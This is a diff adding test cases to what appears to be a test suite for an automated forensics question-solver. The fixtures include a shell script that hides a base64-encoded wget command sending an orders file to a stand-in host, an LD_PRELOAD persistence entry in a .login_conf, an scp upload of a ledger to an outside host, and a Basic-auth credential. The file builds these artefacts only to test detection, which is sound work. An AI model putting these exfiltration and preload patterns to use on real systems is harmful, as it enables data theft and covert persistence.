@@ -1462,5 +1462,100 @@ eq("domain EXAMPLE is not a file name", None, fa.pick_from_sentence(
 eq("capitalised buyer name", "Hollin & Webb Textiles", fa.pick_from_sentence(
     "To which buyer was it sold?", "sold to Hollin & Webb Textiles, 300 GBP, collect Friday"))
 
+# --- tinyproxy: the client whose tunnel went to a given port; the upstream proxy it forwards to
+import gzip as _gz
+os.makedirs(d + "/tp/log", exist_ok=True); os.makedirs(d + "/tp/etc", exist_ok=True)
+with _gz.open(d + "/tp/log/tinyproxy.log.2.gz", "wt") as g:
+    g.write("CONNECT   Mar 03 08:00:01.100 [77]: Connect (file descriptor 5): 172.20.4.11\n"
+            "CONNECT   Mar 03 08:00:01.104 [77]: Request (file descriptor 5): CONNECT news.quarry.example:443 HTTP/1.1\n"
+            "CONNECT   Mar 03 22:15:40.900 [77]: Connect (file descriptor 8): 172.20.4.63\n"
+            "CONNECT   Mar 03 22:15:40.903 [77]: Request (file descriptor 8): CONNECT relay.kilnpost.example:587 HTTP/1.1\n")
+open(d + "/tp/etc/tinyproxy.conf", "w").write("Port 8888\n#Upstream http old.example:3128\nUpstream http hop.slatecove.example:8080\n")
+redirect("/var/log/tinyproxy", d + "/tp/log")
+eq("tinyproxy client by port", ("s_tinyproxy_port_client", ["172.20.4.63"]), solve(
+    "Older tinyproxy logs were compressed. Which client address used tinyproxy to reach a mail submission service on port 587? ( EXAMPLE: 10.1.1.1 )"))
+restore()
+redirect("/etc/tinyproxy", d + "/tp/etc")
+eq("tinyproxy upstream", ("s_tinyproxy_upstream", ["hop.slatecove.example"]), solve(
+    "Instead of fetching pages itself, tinyproxy relays through an upstream server. Name that server. ( EXAMPLE: cache.example.org )"))
+restore()
+
+# --- .viminfo: what a substitute command put in; a base64 command in a script; a Basic auth password
+real_named, real_homes = fa.named_homes, fa.home_dirs
+os.makedirs(d + "/hv/ossian/bin", exist_ok=True)
+open(d + "/hv/ossian/.viminfo", "w").write(
+    "# Command Line History (newest to oldest):\n:x\n:%s/^listen 10\\.9\\.0\\.0\\/24$/listen 0.0.0.0\\/0/g\n:set ic\n"
+    "\n# Last Substitute String:\n$listen 0.0.0.0/0\n")
+cmd = "wget --post-file=/srv/kiln/orders.csv https://sink.ashpit.example/u"
+open(d + "/hv/ossian/bin/sync-glaze.sh", "w").write("#!/bin/sh\necho " + base64.b64encode(cmd.encode()).decode() + " | base64 -d | sh\n")
+fa.named_homes = lambda q: [d + "/hv/ossian"]; fa.home_dirs = lambda: [d + "/hv/ossian"]
+eq("viminfo substitute range", ("s_viminfo_subst", ["0.0.0.0/0"]), solve(
+    "ossian edited a config in Vim; the .viminfo file still lists the :s command. Which network did the edit allow? ( EXAMPLE: 172.16.0.0/12 )"))
+eq("base64 script host", ("s_b64_script_host", ["sink.ashpit.example"]), solve(
+    "One of ossian's shell scripts hides its command as base64. Which server receives the orders file? ( EXAMPLE: files.example.net )"))
+fa.named_homes, fa.home_dirs = real_named, real_homes
+os.makedirs(d + "/capdir", exist_ok=True)
+open(d + "/capdir/wire.txt", "w").write(
+    "11:02:00.1 IP 172.20.4.5.40000 > 172.20.4.9.80: Flags [P.]\nGET /status HTTP/1.1\nHost: 172.20.4.9\n"
+    "Authorization: Basic " + base64.b64encode(b"kilnop:Ember!Glaze42").decode() + "\n\n")
+eq("basic auth password", ("s_basic_auth", ["Ember!Glaze42"]), solve(
+    f"A packet dump saved in {d}/capdir contains a request using HTTP basic auth. What password did it carry? ( EXAMPLE: Secret99 )"))
+
+# --- package checksums: dpkg --verify, narrowed to the folder the question names; config files left out
+real_run, real_which = fa.subprocess.run, fa.shutil.which
+class _R:
+    stdout = "??5??????   /usr/sbin/ntpdc\n??5?????? c /etc/kiln.conf\n??5??????   /usr/bin/stat\nmissing     /usr/bin/gone\n"; stderr = ""
+fa.shutil.which = lambda n: "/usr/bin/dpkg" if n == "dpkg" else None
+fa.subprocess.run = lambda *a, **k: _R()
+eq("package checksum in a folder", ("s_pkg_verify", ["/usr/bin/stat"]), solve(
+    "A file under /usr/bin was altered: its hash no longer agrees with what its package recorded. Full path? ( EXAMPLE: /usr/bin/id )"))
+fa.subprocess.run, fa.shutil.which = real_run, real_which
+
+# --- FreeBSD: a newsyslog entry with the R flag; a user's ~/.login_conf with a loader variable
+os.makedirs(d + "/nsl/newsyslog.conf.d", exist_ok=True)
+open(d + "/nsl/newsyslog.conf", "w").write("# logfilename [owner:group] mode count size when flags [/pid_file] [sig_num]\n"
+    "/var/log/messages\t\t644  5     100  @0101T JC\n")
+open(d + "/nsl/newsyslog.conf.d/kiln.conf", "w").write(
+    "/var/log/kilnd.log\troot:wheel\t640  7  *  @T00  JCR  /usr/local/sbin/kiln-rotate-hook\n"
+    "/var/log/glaze.log\t\t640  7  *  @T00  JC  /var/run/glaze.pid\n")
+redirect("/etc/newsyslog.conf", d + "/nsl/newsyslog.conf")
+eq("newsyslog R flag command", ("s_newsyslog_rcmd", ["/usr/local/sbin/kiln-rotate-hook"]), solve(
+    "When newsyslog rotates kilnd's log, the entry's R flag makes it run a program. Give that program's path. ( EXAMPLE: /usr/sbin/prog )"))
+restore()
+import collections as _co
+_Pw = _co.namedtuple("_Pw", "pw_name pw_dir")
+os.makedirs(d + "/lc/tamar", exist_ok=True); os.makedirs(d + "/lc/jowan", exist_ok=True)
+open(d + "/lc/tamar/.login_conf", "w").write("me:\\\n\t:setenv=LD_PRELOAD=/var/db/.k/libk.so:\n")
+open(d + "/lc/jowan/.login_conf", "w").write("me:lang=en_GB.UTF-8:\n")
+real_getpwall = fa.pwd.getpwall
+fa.pwd.getpwall = lambda: [_Pw("tamar", d + "/lc/tamar"), _Pw("jowan", d + "/lc/jowan")]
+eq("login_conf loader user", ("s_login_conf_user", ["tamar"]), solve(
+    "Whose own .login_conf preloads a library into everything that account runs? ( EXAMPLE: bob )"))
+fa.pwd.getpwall = real_getpwall
+
+# --- a look-alike host in browser history
+real_dbs, real_urls = fa.browser_dbs, fa.history_urls
+fa.named_homes = lambda q: ["/h/morvah"]
+fa.browser_dbs = lambda h: ["/h/morvah/.mozilla/firefox/x.default/places.sqlite"]
+fa.history_urls = lambda db: ["https://www.kilnworks.example/orders", "https://www.kiln-works.example/pay?o=7",
+                              "https://forecast.met.example/today"]
+eq("look-alike host", ("s_lookalike_host", ["www.kiln-works.example"]), solve(
+    "morvah's browser history shows a fake shop page copied from the pottery's own site. Which host was the look-alike? ( EXAMPLE: www.example.org )"))
+fa.named_homes, fa.browser_dbs, fa.history_urls = real_named, real_dbs, real_urls
+
+# --- scp target in a FreeBSD sh history; a labelled phrase; a rotated note's code with an example shape
+os.makedirs(d + "/sh/usr/home/pedrek", exist_ok=True)
+open(d + "/sh/usr/home/pedrek/.sh_history", "w").write("cd /tmp\nscp /tmp/ledger.ods drop@vault.mizzen.example:in/\nexit\n")
+real_hl = fa.history_lines
+fa.history_lines = lambda: [(d + "/sh/usr/home/pedrek/.sh_history", l) for l in open(d + "/sh/usr/home/pedrek/.sh_history").read().splitlines()]
+eq("scp host in sh history", ("s_history_upload_host", ["vault.mizzen.example"]), solve(
+    "pedrek's shell history has an scp of the ledger to another machine. Which machine? ( EXAMPLE: srv.example.org )"))
+fa.history_lines = real_hl
+eq("labelled phrase after a colon", "kiln door warped", fa.pick_from_sentence(
+    "What defect does the original note give? ( EXAMPLE: lid loose )", "11 May firing, defect noted: kiln door warped, firing cancelled"))
+eq("rotated note code by example shape", "6082", fa.rotation_answer(
+    "A ROT13 memo gives the alarm code. Which code? ( EXAMPLE: 0000 )",
+    codecs.encode("Memo for the night shift. The key is in the office; the alarm code 6082 must be entered by the door.", "rot13")))
+
 print("ok" if not fails else f"{fails} failure(s)")
 sys.exit(1 if fails else 0)
